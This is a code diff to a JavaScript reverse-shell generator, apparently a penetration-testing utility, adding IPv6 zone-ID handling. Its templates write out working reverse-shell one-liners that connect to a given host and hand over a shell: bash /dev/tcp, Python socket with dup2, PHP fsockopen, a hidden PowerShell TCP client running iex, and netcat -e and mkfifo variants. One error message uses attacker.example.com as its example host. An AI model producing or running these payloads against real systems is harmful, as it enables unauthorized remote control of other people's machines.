@@ -42,9 +42,22 @@ export function initRevshellTool() {
   const assertSafeShellArgs = (ip, port) => {
     if (!/^[A-Za-z0-9.:_%-]+$/.test(ip) || !/^\d+$/.test(port)) throw new Error('Unsafe target/port');
   };
+  // RFC 6874 URI form fe80::1%25eth0: socket/shell APIs expect the literal
+  // zone form fe80::1%eth0 — emitting %25 verbatim makes every template look
+  // for an interface literally named "%25eth0". Decode the zone (the part
+  // after the first %25) as percent-encoding, then re-join with '%'.
+  const normalizeShellTarget = (ip) => {
+    // Non-greedy: the FIRST %25 is the zone delimiter (RFC 6874); a zone
+    // legitimately containing an encoded %25 later must not become the split.
+    const m = /^(.*?)%25(.*)$/i.exec(ip);
+    if (!m) return ip;
+    let zone = m[2];
+    try { zone = decodeURIComponent(zone); } catch { /* keep raw zone text */ }
+    return `${m[1]}%${zone}`;
+  };
   const rsTemplates = {
     bash: (ip, p) => `${ipv6Note(ip)}bash -i >& /dev/tcp/${ip}/${p} 0>&1`,
-    python: (ip, p) => `python3 -c 'import socket,subprocess,os;af=socket.AF_INET6 if ":" in "${ip}" else socket.AF_INET;s=socket.socket(af,socket.SOCK_STREAM);s.connect(("${ip}",${p},0,0) if af==socket.AF_INET6 else ("${ip}",${p}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
+    python: (ip, p) => `python3 -c 'import socket,subprocess,os;s=socket.create_connection(("${ip}",${p}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
     php: (ip, p) => `php -r '$sock=fsockopen("${ip}",${p});$proc=proc_open("/bin/sh -i", array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);'`,
     powershell: (ip, p) => `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "$client = New-Object System.Net.Sockets.TCPClient('${ip}',${p});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"`,
     netcat: (ip, p) => isIpv6Target(ip) ? `nc -6 -e /bin/sh ${ip} ${p}\n# Alt (no -e): rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc -6 ${ip} ${p} >/tmp/f` : `nc -e /bin/sh ${ip} ${p}\n# Alt (no -e): rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${p} >/tmp/f`,
@@ -101,7 +114,7 @@ export function initRevshellTool() {
       fail('Error: Enter a port 1-65535 (e.g. 4444).', $('rsPort'));
       return;
     }
-    const ip = ipRaw;
+    const ip = normalizeShellTarget(ipRaw);
     const port = portRaw;
     if (!isValidTarget(ip)) {
       fail('Error: Invalid target. Use a valid IPv4 (10.0.0.1), IPv6 (::1), or hostname (attacker.example.com).');
